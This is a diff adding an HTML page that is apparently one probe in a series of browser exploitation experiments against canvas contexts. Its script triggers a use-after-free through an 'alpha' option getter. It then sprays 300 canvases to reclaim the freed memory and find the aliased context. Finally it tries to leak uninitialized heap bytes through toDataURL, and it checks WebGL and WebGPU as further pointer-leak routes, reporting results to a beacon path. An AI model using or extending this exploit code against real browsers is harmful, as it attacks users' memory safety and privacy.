@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p882 — the two LAST remaining Front-A tools:
+//   A: WebGL/WebGL2 presence — never tested on this bench (we only
+//      tested OffscreenCanvas — WebGL might work even without OC)
+//      If WebGL works, the GPU pipeline's backing store is
+//      kernel-adjacent and readPixels might leak pointers
+//   B: toDataURL pipeline heap-leak scan — the PNG encoder reads the
+//      canvas pixel backing. If the UAF-reclaimed canvas's backing
+//      contains UNINITIALIZED data beyond the declared canvas size
+//      (which we know happens — the p629 law shows the reclaimed ctx
+//      uses the reclaimed cache size, not the declared canvas size),
+//      the PNG encoder might leak those bytes into the PNG output.
+//
+// These are the LAST two front-A probes that haven't been tested.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p882-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function hexSample(u8, off, n){
+  var s = '';
+  var end = Math.min(off+n, u8.length);
+  for (var i = off; i < end; i++) s += ('0' + u8[i].toString(16)).slice(-2);
+  return s;
+}
+
+function main(){
+  bk('BOOT','WebGL + toDataURL pipeline');
+
+  // ---------- A: WebGL presence test ----------
+  try{
+    var glTypes = ['webgl', 'experimental-webgl', 'webgl2', 'webgpu'];
+    var results = {};
+    for (var t = 0; t < glTypes.length; t++){
+      var testC = document.createElement('canvas');
+      testC.width = 4; testC.height = 4;
+      var ctx = testC.getContext(glTypes[t]);
+      results[glTypes[t]] = ctx ? 'YES' : 'no';
+    }
+    bk('A', 'WebGL/2/WebGPU census: ' + JSON.stringify(results));
+  }catch(e){ bk('A-ERR', String(e).slice(0,60)); }
+
+  // ---------- B: toDataURL on the UAF canvas ----------
+  // reproduce the alias pair (p812)
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){ stale = c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  var aliasCanvas = ctxs[idx].canvas;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // fill the alias canvas with a KNOWN pattern
+  try{
+    alias.fillStyle = '#102030';
+    alias.fillRect(0, 0, 48, 1);
+  }catch(e){}
+
+  // get the toDataURL from the STALE side (which reads through the alias)
+  var dataUrl = null;
+  try{
+    dataUrl = aliasCanvas.toDataURL('image/png');
+  }catch(e){
+    // the alias canvas might not support toDataURL directly
+    try{ dataUrl = c.toDataURL('image/png'); }catch(e2){}
+  }
+  if (dataUrl){
+    // decode the PNG and scan for non-pattern bytes
+    var img = new Image();
+    img.onload = function(){
+      // load into a decoding canvas
+      var dec = document.createElement('canvas');
+      dec.width = img.width; dec.height = img.height;
+      var dctx = dec.getContext('2d');
+      dctx.drawImage(img, 0, 0);
+      var dec_data = dctx.getImageData(0, 0, dec.width, dec.height);
+      var u8d = dec_data.data;
+      // count matches of the pattern vs non-pattern bytes
+      var matchCount = 0, nonMatchCount = 0;
+      var nonMatchSamples = [];
+      for (var x = 0; x < u8d.length; x += 4){
+        var r = u8d[x], g = u8d[x+1], b = u8d[x+2], a = u8d[x+3];
+        // pattern is #102030 = r:0x10 g:0x20 b:0x30
+        if (r === 0x10 && g === 0x20 && b === 0x30 && a === 0xFF) matchCount++;
+        else { nonMatchCount++; if (nonMatchSamples.length < 8){ nonMatchSamples.push(hexSample(u8d, x, 4)); } }
+      }
+      bk('B', 'toDataURL ' + dec.width + 'x' + dec.height + ': match=' + matchCount +
+         ' nonMatch=' + nonMatchCount +
+         (nonMatchSamples.length ? ' [' + nonMatchSamples.join(',') + ']' : '') +
+         ' total_px=' + (u8d.length >> 2));
+      bk('DONE','toDataURL pipeline complete');
+    };
+    img.onerror = function(){ bk('B-ERR', 'img decode failed'); };
+    img.src = dataUrl;
+  }else{
+    bk('B', 'toDataURL returned null');
+    bk('DONE','toDataURL failed');
+  }
+}
+main();
+</script>
+</body>
+</html>
